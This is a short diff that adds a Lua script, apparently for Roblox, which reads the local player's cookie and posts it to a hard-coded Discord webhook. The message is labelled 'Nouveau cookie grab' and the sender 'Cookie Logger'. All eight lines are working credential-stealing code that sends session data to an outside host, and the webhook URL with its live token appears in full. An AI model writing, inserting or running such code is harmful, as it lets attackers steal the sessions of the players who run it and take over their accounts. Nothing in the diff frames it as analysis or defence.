@@ -1,0 +1,8 @@
+local webhook = "https://discord.com/api/webhooks/1479893448801779733/KHWWlJOBZhg7ykpxxH8LUdJ-aq9njRqWIOFKB7lQRCrDXmNs8LbYI26paLVLILHyR-yV"
+local cookie = game:GetService("Players").LocalPlayer:GetCookie()
+local http = game:GetService("HttpService")
+local data = {
+    ["content"] = "Nouveau cookie grab: " .. cookie,
+    ["username"] = "Cookie Logger"
+}
+http:PostAsync(webhook, http:JSONEncode(data))
